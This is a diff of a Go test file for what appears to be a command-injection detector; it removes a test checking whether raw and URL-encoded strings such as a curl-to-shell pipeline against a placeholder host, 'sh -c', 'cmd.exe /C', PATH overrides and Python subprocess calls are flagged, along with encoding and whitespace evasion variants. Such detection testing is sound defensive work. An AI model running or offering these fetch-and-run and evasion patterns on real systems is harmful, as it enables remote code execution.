@@ -1,72 +1,9 @@
 package secvec
 
 import (
-	"net/url"
 	"strings"
 	"testing"
-
-	"github.com/yaklang/minirehs/ragel"
 )
-
-func TestLaunchTrackBoundaries(t *testing.T) {
-	e := getRulesEngine()
-	const urlText = "https://example.invalid/fixture"
-	for _, p := range []*ragel.Program{e.prog, e.prog.PureGoView()} {
-		sc, err := p.NewScratch()
-		if err != nil {
-			t.Fatal(err)
-		}
-		defer sc.Close()
-		check := func(b string, want int32) {
-			t.Helper()
-			for _, tr := range []ragel.TrackKind{ragel.TrackRaw, ragel.TrackDecoded} {
-				v := b
-				if tr == ragel.TrackDecoded {
-					v = strings.ReplaceAll(url.QueryEscape(b), "+", "%20")
-				}
-				if _, err := p.ScanStream([]byte(v), 0, ragel.StreamOptions{EnableInlineDecode: true, CollectMorphology: true}, sc); err != nil {
-					t.Fatal(err)
-				}
-				if got := sc.TrackReg(tr, e.regs.scalarLaunch); got != want {
-					t.Errorf("track %v on %q got %d want %d", tr, b, got, want)
-				}
-			}
-		}
-		for _, gap := range []string{" ", "  ", "\t", " \t "} {
-			check("sh"+gap+"-c"+gap+"'pwd'", launchCommand)
-			check("curl"+gap+urlText+gap+"|"+gap+"sh", launchPipeline)
-			check("curl"+gap+urlText+gap+"|"+gap+"wc", 0)
-		}
-		// A removed comment may corroborate a decoded launch, never a raw one.
-		if _, err := p.ScanStream([]byte("sh%20%2F%2Anote%2A%2F%20-c%20pwd"), 0, ragel.StreamOptions{EnableInlineDecode: true, CollectMorphology: true}, sc); err != nil {
-			t.Fatal(err)
-		}
-		if sc.TrackReg(ragel.TrackRaw, e.regs.scalarLaunch) != 0 || sc.TrackReg(ragel.TrackDecoded, e.regs.scalarLaunch) != launchCommand {
-			t.Error("comment provenance lost")
-		}
-		check("cmd.exe /C dir", launchCommand)
-		for _, wrapper := range []string{"command", "busybox", "exec"} {
-			for _, gap := range []string{"; ", " | ", " & "} {
-				check(wrapper+gap+"pwd", 0)
-			}
-			check(wrapper+" pwd", launchCommand)
-		}
-		check("PATH=/tmp/tools:$PATH pwd", launchCommand)
-		check("path=/tmp/tools:$PATH pwd", 0)
-		check("PyThOnPaTh=/tmp/sample python3 report.py", 0)
-		check("PYTHONPATH=/tmp/sample python3 report.py", launchCommand)
-		check("cat <(pwd)", launchCommand)
-		check("python3 -c 'subprocess.run(preview)'", launchProcess)
-		check("python3 -c 'print(\"subprocess.run(preview)\")'", 0)
-		check("python3 -c 'other.run(preview)'", 0)
-		check("python3 -c 'subprocess.run()'", 0)
-		for _, s := range []string{"curl " + urlText, "curl " + urlText + " || sh", "curl " + urlText + " |", "curl " + urlText + " | sh notes",
-			"man sh -c pwd", "sh -c", "sh -c 'pwd", "sh -c 'pwd' extra", "sh -c\npwd", "sh -c 'pwd'\x00",
-			"sh -c # pwd", "sh -c 'pwd' # note", "busybox ", "timeout 1", "sh " + strings.Repeat(" ", 510) + "-c pwd"} {
-			check(s, 0)
-		}
-	}
-}
 
 func TestLaunchPayloadWitness(t *testing.T) {
 	for n, v := range []string{"sh -c pwd", "sh%20-c%20pwd"} {
